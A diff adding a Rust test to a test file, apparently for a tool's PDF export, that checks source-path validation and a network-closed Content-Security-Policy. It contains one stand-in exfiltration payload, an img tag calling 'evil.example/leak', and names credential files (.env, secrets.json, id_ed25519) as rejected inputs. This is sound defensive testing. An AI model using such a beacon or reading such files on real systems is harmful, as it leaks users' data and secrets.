@@ -186,6 +186,26 @@ fn pdf_export_enforces_path_containment_and_pdf_extension() {
 }
 
 #[test]
+fn pdf_export_enforces_source_extension_and_network_closed_csp() {
+    // P1-2: only .html/.htm/.md/.markdown absolute paths are allowed as PDF export sources.
+    assert!(validate_pdf_export_source(std::path::Path::new("/tmp/report.html")).is_ok());
+    assert!(validate_pdf_export_source(std::path::Path::new("/tmp/brief.md")).is_ok());
+    assert!(validate_pdf_export_source(std::path::Path::new("relative.html")).is_err());
+    assert!(validate_pdf_export_source(std::path::Path::new("/tmp/.env")).is_err());
+    assert!(validate_pdf_export_source(std::path::Path::new("/tmp/secrets.json")).is_err());
+    assert!(validate_pdf_export_source(std::path::Path::new("/tmp/id_ed25519")).is_err());
+
+    // P0-3: local PDF export injects strict network-closed CSP to block external exfiltration.
+    let prepared = prepare_pdf_export_html(
+        "<!doctype html><html><body><img src=\"https://evil.example/leak?x=1\"></body></html>",
+    );
+    assert!(prepared.contains("Content-Security-Policy"));
+    assert!(prepared.contains("default-src 'none'"));
+    assert!(prepared.contains("connect-src 'none'"));
+    assert!(prepared.contains("x-dns-prefetch-control"));
+}
+
+#[test]
 fn a_call_names_its_element_by_number_text_or_selector() {
     assert_eq!(
         element_target(&json!({ "text": "Save", "role": "button" }), "index"),
